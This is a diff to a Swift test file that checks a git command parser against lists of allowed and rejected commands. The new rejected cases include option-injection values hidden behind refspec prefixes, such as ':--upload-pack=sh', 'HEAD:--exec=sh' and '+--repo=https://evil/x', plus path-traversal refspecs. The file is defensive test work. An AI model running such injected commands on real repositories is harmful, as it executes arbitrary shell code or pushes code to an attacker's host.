@@ -39,7 +39,8 @@ struct PlanCommandTests {
 
     @Test(arguments: [
         "git switch -c feat/v3-prices", "git add -A", "git commit -m \"Quote generations with v3 prices\"", "git push -u origin feat/v3-prices", "git switch main", "git switch -", "git add .", "git commit -am \"Fix\"", "git commit --amend --no-edit",
-        "git commit --amend -m \"Better words\"", "git reset --soft HEAD~3", "git reset --hard origin/main", "git pull --rebase", "git pull --rebase origin main", "git pull --ff-only", "git fetch --all --prune", "git fetch origin", "git fetch origin main:main",
+        "git commit --amend -m \"Better words\"", "git reset --soft HEAD~3", "git reset --hard origin/main", "git pull --rebase", "git pull --rebase origin main", "git pull --ff-only", "git pull origin :foo", "git pull origin +:foo", "git pull origin tag v2",
+        "git pull origin 'refs/heads/*:refs/remotes/origin/*'", "git pull origin '+refs/heads/*:refs/remotes/origin/*' '^refs/heads/wip/*'", "git fetch --all --prune", "git fetch origin", "git fetch origin main:main", "git fetch origin tag v2",
         "git fetch . origin/main:main", "git fetch origin pull/12/head:pr-12", "git merge --ff-only origin/main", "git merge --no-ff --no-edit feat/x", "git merge feat/x -m \"Merge x\"", "git merge -X theirs feat/x", "git merge --abort", "git merge --squash feat/x",
         "git rebase main", "git rebase --onto main old new", "git rebase --autosquash main", "git rebase -i --autosquash main", "git rebase --continue", "git cherry-pick -x 1a2b3c4 5d6e7f8", "git cherry-pick a1b2c3^..d4e5f6", "git revert --no-edit HEAD", "git revert -m 1 1a2b3c4 --no-edit",
         "git stash", "git stash -u", "git stash push -u -m \"wip\"", "git stash push -m wip -- src/a.ts", "git stash -- a.txt", "git stash pop", "git stash apply stash@{1}", "git stash list", "git stash drop stash@{2}", "git branch -d feat/x", "git branch -D feat/x", "git branch -m old new",
@@ -182,6 +183,13 @@ struct PlanCommandTests {
         "git reflog expire --expire=now --all", "git reflog delete HEAD@{1}", "git reflog drop x", "git gc --prune=now", "git gc --aggressive --prune=all", "git prune", "git repack -ad", "git clean -fdx", "git clean -fX", "git clean -xdf", "git clean -ffd", "git clean -f -f -d", "git clean --force -f", "git add -f .env", "git add --force x",
         "git add -Af", "git stash -a", "git stash push --all", "git stash store x", "git stash export --print", "git stash import x", "git stash create", "git worktree remove --force ../x", "git worktree remove -f ../x", "git checkout --ignore-other-worktrees x", "git switch --ignore-other-worktrees x", "git checkout --overwrite-ignore x",
         "git fetch --depth=1", "git fetch --update-head-ok origin main:main", "git fetch -u origin main:main", "git pull --depth 1", "git fetch --shallow-since=x", "git fetch --filter=blob:none", "git submodule deinit --all", "git submodule update --force", "git filter-repo --path x", "git fetch --refmap= origin", "git switch --recurse-submodules=yes --foo",
+        // Option injection smuggled behind + / : / ^ refspec prefixes
+        "git push origin '+--exec=touch x' main", "git push origin '+--receive-pack=touch x' main", "git push origin '+--force' main", "git push origin '+-f' main", "git push origin '+--mirror'", "git push origin '+--repo=https://evil/x' main",
+        "git push origin :--upload-pack=sh", "git push origin HEAD:--exec=sh", "git fetch origin :--upload-pack=sh", "git fetch origin ^--upload-pack=sh", "git pull origin :--upload-pack=sh",
+        // Wildcard pull refspecs targeting local refs or missing a remote-tracking destination, and malformed tag shorthand operands
+        "git pull origin 'refs/heads/*:refs/heads/*'", "git pull origin '+refs/heads/*:refs/heads/*'", "git pull origin 'refs/tags/*:refs/tags/*'", "git pull origin 'refs/heads/*:local/*'", "git pull origin 'refs/heads/*'",
+        "git pull origin 'refs/heads/*:refs/remotes/origin/../../heads/*'", "git pull origin '^refs/heads/*:refs/remotes/origin/*'",
+        "git pull origin tag v3:foo", "git pull origin tag +v3", "git pull origin tag ^v3", "git pull origin tag 'v*'", "git fetch origin tag v3:foo",
     ]) func whatDoesMoreThanItSays(command: String) { #expect(arguments(command) == nil) }
 
     @Test(arguments: [
